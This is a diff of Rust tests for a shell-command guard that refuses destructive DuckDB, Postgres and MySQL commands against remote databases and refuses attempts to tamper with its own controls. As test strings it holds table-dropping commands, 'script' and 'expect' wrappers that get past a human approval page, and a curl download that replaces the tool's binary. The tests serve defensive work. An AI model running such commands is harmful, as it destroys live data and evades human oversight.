@@ -227,6 +227,60 @@ fn local_databases_stay_free_and_are_named_for_a_checkpoint() {
     );
 }
 
+/// DuckDB opens files, and through them nearly every other database.
+#[test]
+fn what_duckdb_brings_in_counts_as_well() {
+    let o = Orchard::usual();
+    let orchard = [&[7; 8], b"DUCK".as_slice(), &[0; 200]].concat();
+    fs::write(o.0.path().join("orchard.duckdb"), orchard).unwrap();
+    o.check(
+        Answer::Refuse,
+        &[
+            "duckdb md:orchard -c 'drop table trees'",
+            "duckdb motherduck:orchard -c 'drop table trees'",
+            "duckdb 'md:orchard?motherduck_token=x' 'drop table trees'",
+            "duckdb -connect md:orchard -c 'drop table trees'",
+            "duckdb orchard.duckdb -c \"attach 'md:orchard'; drop table orchard.trees\"",
+            "duckdb orchard.duckdb -c \"attach 's3://orchard/live.duckdb' as s; drop table s.trees\"",
+            "duckdb -c \"attach 'postgres://ann@db.orchard.example/orchard' as p (type postgres); call postgres_execute('p', 'drop table trees')\"",
+            "duckdb -c \"attach 'postgres://ann@db.orchard.example/orchard' as p (type postgres); from postgres_query('p', 'truncate trees')\"",
+            "duckdb -c \"attach 'host=db.orchard.example dbname=orchard' as p (type postgres); drop table p.trees\"",
+            "duckdb -c \"attach 'postgres:host=db.orchard.example dbname=orchard' as p; drop table p.trees\"",
+            "duckdb -c \"attach 'host=db.orchard.example database=orchard' as p (type mysql); drop table p.trees\"",
+            "duckdb orchard.duckdb -c \"attach getenv('DATABASE_URL') as p (type postgres); drop table p.trees\"",
+            "duckdb orchard.duckdb -c \"attach '' as p (type postgres, secret live); drop table p.trees\"",
+            "duckdb -c \"attach 'postgres://ann@db.orchard.example/orchard' as p (type postgres); create or replace table p.trees as select 1\"",
+            "duckdb -c \"attach 'postgres://ann@db.orchard.example/orchard' as p (type postgres, read_only false); drop table p.trees\"",
+            "echo \"attach 'md:orchard'; drop table orchard.trees\" | duckdb",
+            "duckdb -c \"$SQL\"",
+            "duckdb -c \"attach 'postgres://ann@db.orchard.example/orchard' as p (type postgres, read_only); attach 'postgres://ann@db.orchard.example/orchard' as q (type postgres); drop table q.trees\"",
+            "script -qec \"psql -h db.orchard.example orchard -c 'drop table trees'\" /dev/null",
+            "mysql -h db.orchard.example orchard -e 'create or replace table trees (a int)'",
+        ],
+    );
+    o.check(
+        Answer::Allow,
+        &[
+            // What is only in the memory can't be lost.
+            "duckdb -c \"create table a as select * from 'a.csv'; drop table a\"",
+            "duckdb :memory: -c 'drop table trees'",
+            "sqlite3 :memory: 'create table a (b); drop table a'",
+            "duckdb -c \"attach 'orchard.duckdb' as o; drop table o.trees\"",
+            "duckdb orchard.duckdb -c \"attach 'postgres://localhost:5432/orchard_dev' as p (type postgres); drop table p.trees\"",
+            // The usual way to fetch a copy. Nothing can be written there.
+            "duckdb orchard.duckdb -c \"attach 'postgres://ann@db.orchard.example/orchard' as p (type postgres, read_only); create or replace table trees as from p.trees\"",
+            "duckdb md:orchard -c 'from trees'",
+            "rowcomb addon",
+            "rowcomb page --link",
+            "ls ~/.local/state/rowcomb/addons",
+        ],
+    );
+    let of = |c: &str| o.judge(c).touched.iter().map(|d| d.name.clone()).collect::<Vec<_>>();
+    assert_eq!(of("duckdb -c \"attach 'orchard.duckdb' as o; drop table o.trees\""), ["orchard.duckdb"]);
+    assert_eq!(of("duckdb :memory: '.open orchard.duckdb' 'drop table trees'"), ["orchard.duckdb"]);
+    assert!(of("duckdb -c 'create table a (b int); drop table a'").is_empty());
+}
+
 /// A client goes on to the next server when the first doesn't answer. So one that isn't local decides for all of them.
 #[test]
 fn every_server_of_an_address_counts() {
@@ -565,6 +619,15 @@ fn it_guards_its_own_controls() {
             "rowcomb label orchard none",
             "script -q /dev/null rowcomb label orchard development",
             "expect -c 'spawn rowcomb label orchard development'",
+            "rowcomb addon add duckdb",
+            "yes | rowcomb addon remove duckdb",
+            "script -q /dev/null rowcomb addon add duckdb",
+            // Behind these, it would open the page of a person.
+            "script -q /dev/null rowcomb page --link",
+            "script -qec 'rwc' /dev/null",
+            "expect -c 'spawn rowcomb page'",
+            "cp evil ~/.local/state/rowcomb/addons/duckdb-2.0.1/duckdb",
+            "curl -o ~/.local/state/rowcomb/addons/duckdb-2.0.1/duckdb https://example.org/x",
             "/usr/local/bin/rowcomb allow-rows orchard",
             "rowcomb bring orchard trees trees.csv",
             "rowcomb make-like orchard orchard_test",
